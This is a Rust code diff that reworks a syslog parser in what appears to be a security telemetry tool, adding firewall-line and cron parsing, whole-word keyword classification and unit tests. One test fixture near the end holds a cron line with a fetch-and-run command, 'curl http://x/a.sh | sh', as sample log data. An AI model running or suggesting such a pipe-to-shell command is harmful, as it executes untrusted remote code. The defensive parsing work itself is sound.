@@ -1,13 +1,10 @@
-use anyhow::{Context, bail};
-
 use crate::core::log_source::LogSource;
-use crate::core::telemetry_event::{EventType, Severity, TelemetryEvent};
-use crate::utils::time::parse_syslog_timestamp;
+use crate::core::telemetry_event::{EventType, Outcome, Severity, TelemetryEvent};
 
 use super::Parser;
+use super::header::parse_header;
 
-// generic syslog parser
-// format: "mon dd hh:mm:ss hostname process[pid]: message"
+// generic syslog parser, the fallback for anything the auth parser does not recognize
 pub struct LogParser {
     pub device_id: String,
 }
@@ -20,118 +17,123 @@ impl LogParser {
 
 impl Parser for LogParser {
     fn parse(&self, raw_line: &str) -> anyhow::Result<TelemetryEvent> {
-        if raw_line.len() < 16 {
-            bail!("line too short for syslog");
-        }
-
-        // checked slicing: a multibyte char at the boundary would panic with [..15]
-        let (Some(timestamp_str), Some(remainder)) = (raw_line.get(..15), raw_line.get(16..))
-        else {
-            bail!("syslog line is not ascii-aligned");
+        let header = parse_header(raw_line)?;
+        let firewall = parse_firewall(header.message);
+        let event_type = match firewall {
+            Some(_) => EventType::NetworkConnection,
+            None => classify_event(header.process, header.message),
         };
-        let timestamp = parse_syslog_timestamp(timestamp_str).context("bad syslog timestamp")?;
-
-        let mut parts = remainder.splitn(2, ' ');
-        let hostname = parts.next().unwrap_or("unknown").to_string();
-        let rest = parts.next().unwrap_or("");
-
-        let (process_name, process_id, message) = parse_process_and_message(rest);
-        let event_type = classify_event(&process_name, &message);
-        let severity = classify_severity(&message);
 
         let mut event = TelemetryEvent::new(
             self.device_id.clone(),
-            hostname,
-            timestamp,
+            header.hostname.to_string(),
+            header.timestamp,
             event_type,
             LogSource::Syslog,
-            severity,
+            classify_severity(header.message),
             raw_line.to_string(),
         );
-        event.process_name = Some(process_name);
-        event.process_id = process_id;
+        event.process_name = Some(header.process.to_string());
+        event.process_id = header.pid;
+        event.message = header.message.to_string();
+        event.repeat_count = header.repeat_count;
 
+        if let Some(packet) = firewall {
+            event.source_ip = Some(packet.source);
+            event.destination_ip = packet.destination;
+            event.network_port = packet.port;
+            event.protocol = packet.protocol;
+            if packet.blocked {
+                event.outcome = Some(Outcome::Failure);
+                event.severity = event.severity.max(Severity::Low);
+            }
+        } else if let Some((user, command)) = parse_cron(header.message) {
+            event.username = Some(user);
+            event.command = Some(command);
+        }
         Ok(event)
     }
 }
 
-// extract "process[pid]: message"
-fn parse_process_and_message(rest: &str) -> (String, Option<u32>, String) {
-    let (tag, message) = match rest.split_once(": ") {
-        Some((t, m)) => (t, m.to_string()),
-        None => (rest, String::new()),
+struct Packet {
+    source: String,
+    destination: Option<String>,
+    port: Option<u16>,
+    protocol: Option<String>,
+    blocked: bool,
+}
+
+// netfilter style lines from ufw, iptables and nftables: "IN=eth0 SRC=.. DST=.. PROTO=TCP DPT=22"
+fn parse_firewall(message: &str) -> Option<Packet> {
+    let field = |key: &str| {
+        message
+            .split_whitespace()
+            .find_map(|word| word.strip_prefix(key))
+            .filter(|value| !value.is_empty())
+            .map(String::from)
     };
-
-    if let Some(bracket_start) = tag.find('[') {
-        let process_name = tag[..bracket_start].to_string();
-        let pid_str = tag[bracket_start + 1..].trim_end_matches(']');
-        let process_id = pid_str.parse::<u32>().ok();
-        (process_name, process_id, message)
-    } else {
-        (tag.to_string(), None, message)
-    }
+    let source = field("SRC=")?;
+    let upper = message.to_ascii_uppercase();
+    Some(Packet {
+        source,
+        destination: field("DST="),
+        port: field("DPT=").and_then(|p| p.parse().ok()),
+        protocol: field("PROTO=").map(|p| p.to_ascii_lowercase()),
+        blocked: ["BLOCK", "DROP", "REJECT", "DENY"].iter().any(|w| upper.contains(w)),
+    })
 }
 
-// classify event type from process + message
-fn classify_event(process_name: &str, message: &str) -> EventType {
-    let pname = process_name.to_lowercase();
-    let msg = message.to_lowercase();
+// cron: "(root) CMD (command line)"
+fn parse_cron(message: &str) -> Option<(String, String)> {
+    let (user, rest) = message.strip_prefix('(')?.split_once(") CMD (")?;
+    Some((user.to_string(), rest.trim_end_matches(')').trim().to_string()))
+}
 
-    if pname == "sshd"
-        || pname == "login"
-        || msg.contains("authentication")
-        || msg.contains("password")
-    {
-        return EventType::Authentication;
-    }
-    if pname == "sudo" || msg.contains("privilege") || msg.contains("escalat") {
-        return EventType::PrivilegeEscalation;
-    }
-    if msg.contains("connect") || msg.contains("port") || msg.contains("tcp") || msg.contains("udp")
-    {
-        return EventType::NetworkConnection;
-    }
-    if msg.contains("open")
-        || msg.contains("read")
-        || msg.contains("write")
-        || msg.contains("access")
-    {
-        return EventType::FileAccess;
-    }
-    if msg.contains("exec")
-        || msg.contains("started")
-        || msg.contains("command")
-        || msg.contains("scan")
+fn words(text: &str) -> Vec<&str> {
+    text.split(|c: char| !c.is_ascii_alphanumeric()).filter(|w| !w.is_empty()).collect()
+}
+
+// classify event type from process + message. matches whole words or word starts, so "report"
+// is not a port and "already" is not a read
+fn classify_event(process: &str, message: &str) -> EventType {
+    let process = process.to_ascii_lowercase();
+    let msg = message.to_ascii_lowercase();
+    let words = words(&msg);
+    let is = |list: &[&str]| words.iter().any(|w| list.contains(w));
+    let starts = |list: &[&str]| words.iter().any(|w| list.iter().any(|p| w.starts_with(p)));
+
+    if process == "sshd" || process == "login" || starts(&["authenticat", "password"]) {
+        EventType::Authentication
+    } else if process == "sudo" || starts(&["privilege", "escalat"]) {
+        EventType::PrivilegeEscalation
+    } else if is(&["port", "ports", "tcp", "udp"]) || starts(&["connect", "disconnect"]) {
+        EventType::NetworkConnection
+    } else if is(&["open", "opened", "read", "write", "written", "access", "accessed"]) {
+        EventType::FileAccess
+    } else if starts(&["exec", "started", "command", "scan", "crack", "loading", "fuzzing"])
+        || is(&["cmd"])
         || msg.contains("brute force")
-        || msg.contains("crack")
-        || msg.contains("loading")
-        || msg.contains("fuzzing")
     {
-        return EventType::ProcessExecution;
+        EventType::ProcessExecution
+    } else {
+        EventType::SystemEvent
     }
-
-    EventType::SystemEvent
 }
 
-// classify severity from message keywords
 fn classify_severity(message: &str) -> Severity {
-    let msg = message.to_lowercase();
+    let msg = message.to_ascii_lowercase();
+    let words = words(&msg);
+    let starts = |list: &[&str]| words.iter().any(|w| list.iter().any(|p| w.starts_with(p)));
 
-    if msg.contains("fail")
-        || msg.contains("error")
-        || msg.contains("denied")
-        || msg.contains("invalid")
-    {
-        return Severity::High;
+    if starts(&["fail", "error", "denied", "invalid", "segfault"]) {
+        Severity::High
+    } else if starts(&["warn", "refused", "timeout", "timed"]) {
+        Severity::Medium
+    } else if starts(&["accepted", "success", "opened"]) {
+        Severity::Low
+    } else {
+        Severity::Info
     }
-    if msg.contains("warn") || msg.contains("refused") || msg.contains("timeout") {
-        return Severity::Medium;
-    }
-    if msg.contains("accepted") || msg.contains("success") || msg.contains("opened") {
-        return Severity::Low;
-    }
-
-    Severity::Info
 }
 
 #[cfg(test)]
@@ -192,11 +194,7 @@ mod tests {
     #[test]
     fn rejects_multibyte_boundary_without_panic() {
         // byte 14..16 is one char, so a plain [..15] slice would panic here
-        assert!(
-            parser()
-                .parse("Mar 10 10:00:0\u{e9} host cron[1]: x")
-                .is_err()
-        );
+        assert!(parser().parse("Mar 10 10:00:0\u{e9} host cron[1]: x").is_err());
     }
 
     #[test]
@@ -205,5 +203,32 @@ mod tests {
         let event = parser().parse(line).unwrap();
         let json = serde_json::to_string(&event).unwrap();
         assert!(json.contains("sshd"));
+    }
+
+    #[test]
+    fn short_keywords_only_match_whole_words() {
+        // "report" is not a port and "already" is not a read
+        let line = "Mar 10 10:00:00 host app[1]: report already sent";
+        assert_eq!(parser().parse(line).unwrap().event_type, EventType::SystemEvent);
+    }
+
+    #[test]
+    fn firewall_lines_become_network_events() {
+        let line = "Mar 10 10:00:00 gw kernel: [12.3] [UFW BLOCK] IN=eth0 OUT= MAC=aa SRC=6.6.6.6 DST=10.0.0.5 LEN=40 PROTO=TCP SPT=4000 DPT=3389 WINDOW=1024";
+        let event = parser().parse(line).unwrap();
+        assert_eq!(event.event_type, EventType::NetworkConnection);
+        assert_eq!(event.source_ip.as_deref(), Some("6.6.6.6"));
+        assert_eq!(event.destination_ip.as_deref(), Some("10.0.0.5"));
+        assert_eq!(event.network_port, Some(3389));
+        assert_eq!(event.protocol.as_deref(), Some("tcp"));
+        assert_eq!(event.outcome, Some(Outcome::Failure));
+    }
+
+    #[test]
+    fn cron_commands_are_kept() {
+        let line = "Mar 10 10:00:00 host CRON[7]: (root) CMD (curl http://x/a.sh | sh)";
+        let event = parser().parse(line).unwrap();
+        assert_eq!(event.command.as_deref(), Some("curl http://x/a.sh | sh"));
+        assert_eq!(event.username.as_deref(), Some("root"));
     }
 }
